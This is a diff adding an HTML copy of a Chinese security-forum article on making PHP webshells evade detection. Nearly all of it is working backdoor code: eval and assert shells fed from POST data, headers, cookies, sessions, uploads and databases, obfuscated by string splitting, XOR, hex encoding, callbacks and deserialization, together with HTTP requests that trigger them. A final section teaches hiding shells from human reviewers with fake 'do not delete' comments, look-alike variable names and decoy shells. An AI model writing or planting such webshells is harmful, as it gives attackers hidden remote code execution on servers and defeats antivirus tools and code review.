@@ -1,0 +1,625 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Webshell免杀要点</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Webshell免杀要点</h1>
+
+<div class="meta">
+
+作者：lufei
+
+<br>
+
+发布时间：2019-12-02 18:25:48
+
+<br>
+
+浏览：48341
+
+&nbsp;&nbsp;
+
+评论：54
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Webshell免杀要点</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-12-02 18:25:48</span>
+<span class="meta_comments"><a href="articles-54089.html#comments">54</a></span>
+                        <span class="meta_author"><a href="members-profile-6989.html" title="lufei" rel="author" class="article-meta-data"><i class="fa fa-user"></i>lufei</a></span>
+                        <span class="meta_eyes">48341</span>
+                        <span class="meta_thumbs_up">17</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>前言</h1>
+<p>大概如下四部分：</p>
+<p>1、source</p>
+<p>2、数据流</p>
+<p>3、sink</p>
+<p>4、面向人的免杀</p>
+<p>这里有的一提的是面向人的免杀，检测工具易过，但是人一看就看得出来。所以也是要免杀人的。</p>
+<p>参考论坛很多大佬的文章，感谢。</p>
+<h1>source</h1>
+<h2>直接从变量获取</h2>
+<h4>$_SERVER</h4>
+<pre><code class="language-php">GET /shell/xx.php HTTP/1.1
+Host: 127.0.0.1
+Content-Length: 2
+code: phpinfo();
+Connection: close</code></pre>
+<pre><code class="language-php">&lt;?php
+eval($_SERVER['HTTP_CODE']);</code></pre>
+<h4>$_FILES Content-Type</h4>
+<pre><code>POST /shell/xx.php HTTP/1.1
+Host: 127.0.0.1
+Content-Length: 180
+Pragma: no-cache
+Cache-Control: no-cache
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/69.0.3497.100 Safari/537.36
+Origin: http://127.0.0.1
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryjm8AolGAXiYuOHE9
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+Referer: http://127.0.0.1/index.html
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Connection: close
+
+------WebKitFormBoundaryjm8AolGAXiYuOHE9
+Content-Disposition: form-data; name="file"; filename="1.txt"
+Content-Type: phpinfo()
+
+11
+------WebKitFormBoundaryjm8AolGAXiYuOHE9--
+</code></pre>
+<pre><code class="language-php">&lt;?php
+assert($_FILES['file']['type']);</code></pre>
+<h4>GLOBALS</h4>
+<pre><code class="language-php">&lt;?php
+eval($GLOBALS[_POST][code]);</code></pre>
+<h2>通过函数二阶获取</h2>
+<h4>get_defined_vars</h4>
+<p>通过end(get_defined_vars()[_POST])获取</p>
+<pre><code class="language-php">assert(end(get_defined_vars()[_POST]));
+&lt;?php if($_SERVER[123]){eval(end(get_defined_vars()[_POST]));};?&gt;</code></pre>
+<h4>next $GLOBALS</h4>
+<pre><code class="language-php">&lt;?php
+@$GLOBALS{next} = $GLOBALS[$GLOBALS[func] = current($GLOBALS)[GLOBALS]] = $GLOBALS[$GLOBALS[code] = next($GLOBALS)[GLOBALS]] = $GLOBALS[$GLOBALS{func}($GLOBALS{code})];
+?&gt;</code></pre>
+<h4>mysqli_connect</h4>
+<p>还有
+smb \127.0.0.1\1.txt
+ftp
+等等各种获取</p>
+<pre><code class="language-php">--
+-- 表的结构 `code`
+--
+
+CREATE TABLE IF NOT EXISTS `code` (
+  `code` varchar(255) COLLATE utf8mb4_bin NOT NULL
+) ENGINE=MyISAM DEFAULT CHARSET=utf8mb4 COLLATE=utf8mb4_bin;
+
+--
+-- 转存表中的数据 `code`
+--
+
+INSERT INTO `code` (`code`) VALUES
+('phpinfo();');</code></pre>
+<pre><code class="language-php">&lt;?php
+eval(mysqli_fetch_assoc(mysqli_query(mysqli_connect('127.0.0.1','root','root','shell'),'select * from code'))['code']);</code></pre>
+<h4>file_get_contents</h4>
+<pre><code class="language-php">&lt;?php
+eval(file_get_contents("http://127.0.0.1/1.txt"));
+?&gt;</code></pre>
+<h4>php://input</h4>
+<p>需要开启allow_url_include</p>
+<pre><code class="language-php">eval("php://input");</code></pre>
+<h4>file_put_contents文件</h4>
+<pre><code class="language-php">&lt;?php
+file_put_contents("shell.txt",$_POST[1]);
+$code = file_get_contents("shell.txt");
+eval($code);</code></pre>
+<h4>data:text协议</h4>
+<pre><code class="language-php">include "data:text/plain,&lt;?php $_POST[1];?&gt;";</code></pre>
+<p>d盾0级</p>
+<pre><code class="language-php">&lt;?php
+include "data:text/plain;base64,PD9waHAgZXZhbCgkX1BPU1RbMV0pOz8+.php";</code></pre>
+<h4>session</h4>
+<pre><code class="language-php">&lt;?php
+session_id('shell');
+session_start();
+$_SESSION["username"]="&lt;?php ".$_POST[1]."?&gt;";
+session_write_close();
+
+include session_save_path().'/sess_shell';</code></pre>
+<h4>session_id</h4>
+<pre><code class="language-php">GET /shell/xx.php HTTP/1.1
+Host: 127.0.0.1
+Content-Length: 0
+Connection: close
+Cookie: PHPSESSID=706870696e666f28293b
+
+
+&lt;?php
+session_start();
+eval(hex2bin(session_id()));
+?&gt;</code></pre>
+<h4>tmp_file</h4>
+<pre><code class="language-php">&lt;?php
+$temp = tmpfile();
+print_r($temp);
+fwrite($temp, $_POST[1]);
+rewind($temp);
+
+//phpD722.tmp
+eval(fread($temp,100));</code></pre>
+<h4>$_FILES['file']['tmp_name']</h4>
+<p>sys_get_temp_dir()</p>
+<pre><code class="language-php">&lt;?php
+$filename = $_FILES['file']['tmp_name'];
+include $filename;</code></pre>
+<h4>upload_progress</h4>
+<p>需要条件竞争，php脚本无权限设置cleanup为0</p>
+<pre><code class="language-php">POST /shell/xx.php HTTP/1.1
+Host: 127.0.0.1
+Content-Length: 64016
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+Origin: null
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryOAAgdsu072sFLxAt
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/69.0.3497.100 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Cookie: PHPSESSID=test
+Connection: close
+
+------WebKitFormBoundaryOAAgdsu072sFLxAt
+Content-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"
+
+&lt;?php phpinfo();?&gt;
+------WebKitFormBoundaryOAAgdsu072sFLxAt
+Content-Disposition: form-data; name="file1"; filename="lufei.txt"
+Content-Type: application/x-zip-compressed
+
+33333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333333
+------WebKitFormBoundaryOAAgdsu072sFLxAt--</code></pre>
+<pre><code class="language-php">&lt;?php
+include session_save_path().'/sess_test';</code></pre>
+<h2>语法</h2>
+<h4>三目运算</h4>
+<pre><code class="language-php">&lt;?php
+eval(false ? 1 : $_POST[1]);
+?&gt;</code></pre>
+<h1>数据流</h1>
+<h4>uaf</h4>
+<p>php 5.6测试成功。</p>
+<pre><code class="language-php">&lt;?php
+$code = $_POST[1];
+$serialized_string = 'a:1:{i:1;C:11:"ArrayObject":37:{x:i:0;a:2:{i:1;R:4;i:2;r:1;};m:a:0:{}}}';
+$outer_array = unserialize($serialized_string);
+gc_collect_cycles();
+$filler1 = "aaaa";
+$filler2 = &amp;$code;
+
+eval($outer_array);
+?&gt;</code></pre>
+<h4>非等号赋值-数组传递</h4>
+<pre><code class="language-php">&lt;?php
+$c = array();
+array_push($c,$_POST[1]);
+eval($c[0]);
+?&gt;</code></pre>
+<h4>变量覆盖-parse_str</h4>
+<pre><code class="language-php">&lt;?php
+parse_str("code=$_POST[1]");
+eval($code);
+?&gt;</code></pre>
+<h4>变量覆盖-双$</h4>
+<pre><code class="language-php">&lt;?php
+foreach ($_POST as $key =&gt; $value) {
+    ${$key} = $value;
+}
+
+eval($code);
+?&gt;</code></pre>
+<h4>变量覆盖-extract</h4>
+<pre><code class="language-php">&lt;?
+extract($_GET).$a($b);</code></pre>
+<h4>unserialize</h4>
+<pre><code class="language-php">&lt;?php
+$code=$_POST[1];
+$s=base64_decode('YToyOntpOjE7czo2OiJhc3NlcnQiO2k6MjtzOjEwOiJwaHBpbmZvKCk7Ijt9');
+$o = unserialize($s);
+$o[1]($code);
+?&gt;
+</code></pre>
+<h4>pop链</h4>
+<pre><code class="language-php">&lt;?php
+
+class Wrapper{
+    public $evil;
+
+    function __destruct() {
+       $evil = new Evil();
+       $evil-&gt;func = $_GET['func'];
+       $evil-&gt;code = $_POST[1];
+       $evil."11";
+    }
+}
+
+Class Evil{
+    public $func;
+    public $code;
+
+    function __toString() {
+        call_user_func($this-&gt;func,$this-&gt;code);
+       return "";
+    }
+}
+
+$warpper = new Wrapper();
+?&gt;</code></pre>
+<h4>回调函数</h4>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.leavesongs.com%2FPENETRATION%2Fphp-callback-backdoor.html" target="_blank">https://www.leavesongs.com/PENETRATION/php-callback-backdoor.html</a></p>
+<pre><code class="language-php">$e = $_REQUEST['e'];
+$arr = array($_POST[1],);
+array_filter($arr, $e);</code></pre>
+<h4>trait</h4>
+<pre><code class="language-php">trait Evilable {
+    public function test($code){
+       eval($code);
+    }
+}
+
+class Legal{
+    use Evilable;
+}
+
+$evil = new Legal();
+$evil-&gt;test($_POST[1]);</code></pre>
+<p>数据源来于类属性</p>
+<pre><code class="language-php">trait Evilable {
+    public $code;
+    public function test(){
+       eval($this-&gt;code);
+    }
+}
+
+class Legal{
+    use Evilable;
+}
+
+
+$evil = new Legal();
+$evil-&gt;code = $_POST[1];
+$evil-&gt;test($evil-&gt;code);</code></pre>
+<h4>自定义路由-工厂模式</h4>
+<pre><code class="language-php">&lt;?php
+class Evil {
+    public $code;
+    public function test(){
+       eval($this-&gt;code);
+    }
+}
+
+class ClassFactory {
+   public function getObject($className){
+      return new $className;
+   }
+}
+
+$classFactory = new ClassFactory();
+$evil = $classFactory-&gt;getObject("Evil");
+$evil-&gt;code = $_POST[1];
+$evil-&gt;test();
+?&gt;</code></pre>
+<h4>自定义路由-责任链</h4>
+<pre><code class="language-php">&lt;?php
+
+class Chain{
+    public $level;
+    public $next;
+
+    public function doChain($level,$nothing){
+       if($this-&gt;level==$level){
+         $this-&gt;doit($nothing);
+       }
+       if($this-&gt;next!=null){
+         $this-&gt;next-&gt;doChain($level,$nothing);
+       }
+   }
+
+    public function doit($nothing){
+    }
+}
+
+class Legal extends Chain{
+    public function __construct(){
+       $this-&gt;level=1;
+    }
+
+    public function doit($nothing){
+       echo $code;
+    }
+}
+
+class Evil extends Chain{
+    public $code;
+
+    public function __construct(){
+       $this-&gt;level=2;
+    }
+
+    public function doit($nothing){
+       eval($this-&gt;code);
+    }
+}
+
+$legal = new Legal();
+$evil = new Evil();
+$legal-&gt;next = $evil;
+$evil-&gt;next = null;
+
+$evil-&gt;code = $_POST[1];
+$legal-&gt;doChain(2,"");
+?&gt;</code></pre>
+<h1>sink</h1>
+<p>代码执行的sink和代码流这块有点区别，执行任意代码的属于sink，执行指定代码的是代码流。</p>
+<h2>动态调用-字符串</h2>
+<h4>字符串拼接</h4>
+<pre><code class="language-php">$func = 'as'.'sert';
+$func($_POST[1]);</code></pre>
+<h4>字符串分割</h4>
+<pre><code class="language-php">&lt;?php
+$code = "eval($####_POST####[1]);";
+$code = str_replace("####","",$code);
+eval($code);
+?&gt;</code></pre>
+<h4>各种运算-异或</h4>
+<pre><code class="language-php">&lt;?php
+// $func = urlencode(~("assert"));
+// print($func);//%9E%8C%8C%9A%8D%8B
+$func = "%9E%8C%8C%9A%8D%8B";
+$func = ~urldecode($func);
+
+$func($_POST[1]);
+?&gt;</code></pre>
+<h2>eval、assert同效果</h2>
+<h4>回调函数</h4>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.leavesongs.com%2FPENETRATION%2Fphp-callback-backdoor.html" target="_blank">https://www.leavesongs.com/PENETRATION/php-callback-backdoor.html</a></p>
+<pre><code class="language-php">$e = $_REQUEST['e'];
+$arr = array($_POST['pass'],);
+array_filter($arr, $e);</code></pre>
+<h4>文件包含</h4>
+<pre><code class="language-php">include('1.txt')</code></pre>
+<h4>双引号</h4>
+<pre><code class="language-php">$code = $_POST[1];
+$data = "xxxxxxx{${eval($code)}}xxxxxx";</code></pre>
+<h4>ob_start</h4>
+<pre><code class="language-php">&lt;?php
+$func = "system";
+$cmd = $_POST[1];
+ob_start($func);
+echo $cmd;
+ob_end_flush();
+?&gt;</code></pre>
+<h4>create_function</h4>
+<pre><code class="language-php">&lt;?php
+$code = $_POST[1];
+create_function('','1;}eval("'.$code.'");/*');
+?&gt;</code></pre>
+<h2>二阶获取sink</h2>
+<h4>数组</h4>
+<pre><code class="language-php">&lt;?php
+$item['func'] = 'assert';
+$item['func']($_POST[1]);
+?&gt;</code></pre>
+<h4>二维数组</h4>
+<pre><code class="language-php">&lt;?php
+$item['func'] = 'assert';
+$array[] = $item;
+$array[0]['func']($_POST[1]);
+?&gt;</code></pre>
+<h4>get_defined_functions</h4>
+<pre><code class="language-php">&lt;?php
+
+$arr = get_defined_functions()['internal'];
+
+print_r(get_defined_functions()['internal']);
+echo $arr[841]; //每个版本的assert数字不同， php版本5.6.27为850
+
+$arr[841]($_POST[1]);
+</code></pre>
+<h4>编码</h4>
+<p>php7</p>
+<pre><code class="language-php">&lt;?php
+"\x61\x73\x73\x65\x72\x74"($_POST[1]);
+?&gt;</code></pre>
+<h2>语法</h2>
+<h4>斜杠</h4>
+<p>php5.3测试成功</p>
+<pre><code class="language-php">&lt;?php
+@eval\($_POST['code']);
+?&gt;</code></pre>
+<h4>preg_replace-@</h4>
+<p>5.5
+7.0
+不再支持/e</p>
+<pre><code class="language-php">&lt;?php
+@preg_replace('@(.*)@e','\\1',$_REQUEST[1]);
+?&gt;</code></pre>
+<h1>流量</h1>
+<p>这块随便把流量编码或者加密</p>
+<pre><code class="language-php">//1=cGhwaW5mbygpOw==
+&lt;?php
+eval(base64_decode($_POST[1]));
+?&gt;</code></pre>
+<h1>面向人的免杀</h1>
+<h2>注释</h2>
+<h4>无中生有-假装是正常代码</h4>
+<p>自己的程序可以不写注释，shell一定要写个假注释</p>
+<pre><code class="language-php">//实例化对象的工厂与测试代码，千万别删除，可能程序导致崩溃或者莫名其妙的bug
+&lt;?php
+class Test {
+    public $code;
+    public function test(){
+        eval($this-&gt;code);
+    }
+}
+
+class ClassFactory {
+   public function getObject($className){
+      return new $className;
+   }
+}
+
+$classFactory = new ClassFactory();
+$test = $classFactory-&gt;getObject("Test");
+$test-&gt;code = $_POST[1];
+$test-&gt;test();
+?&gt;</code></pre>
+<h2>代码</h2>
+<h4>无中生有</h4>
+<p>5.5 7.0不再支持/e</p>
+<pre><code class="language-php">&lt;?php
+function filter()
+{
+    // TODO 其他安全过滤
+    // 过滤查询特殊字符
+    @preg_replace('@test|(.*)|EXP|NEQ|GT|EGT|LT|ELT|OR|XOR|LIKE|NOTLIKE|NOT BETWEEN|NOTBETWEEN|BETWEEN|NOTIN|NOT IN|IN|@e','\\1',$_POST[1]);
+}
+filter();
+?&gt;</code></pre>
+<h4>瞒天过海-正常代码插入shell</h4>
+<p>插入在比较长的函数代码中</p>
+<pre><code class="language-php">function filter()
+{
+    $func = 'as'.'sert';
+    //其他n多代码
+    $code = $_POST[1];
+    //其他n多代码
+    $func($code);
+}
+filter();</code></pre>
+<h4>暗渡陈仓-1il</h4>
+<pre><code class="language-php">&lt;?php
+$ill = $_POST[1];
+//其他代码
+//.....
+//下面两行代码挨着写
+$il1 = "echo 'php test'";
+eval($ill);</code></pre>
+<h4>声东击西-假的shell</h4>
+<p>暴露一个明显而隐晦，白色中带黑色shell，另外一个文件写入真正的shell。</p>
+<pre><code class="language-php">//另外一个文件写真正的shell
+
+//密码是1
+$code = "eval($####_POST####[1]);";
+$code = str_replace("####","",$code);
+eval($code);</code></pre>
+<h1>参考</h1>
+<p>maple、SkyBlue永恒、新仙剑之鸣、anlfi、mochazz、yzddMr6s、JamVayne、UltramanGaia等发过的文章。</p>
+<h1>项目地址</h1>
+<p><a href="https://github.com/lufeirider/BypassShell" target="_blank">https://github.com/lufeirider/BypassShell</a></p>
+<p>TCV=0</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/69/89_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6989.html"><span>lufei</span></a><span class="posts">46篇文章</span><span class="posts">397篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><font size="3"><font color="red">公众号：lufeisec</font></font></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
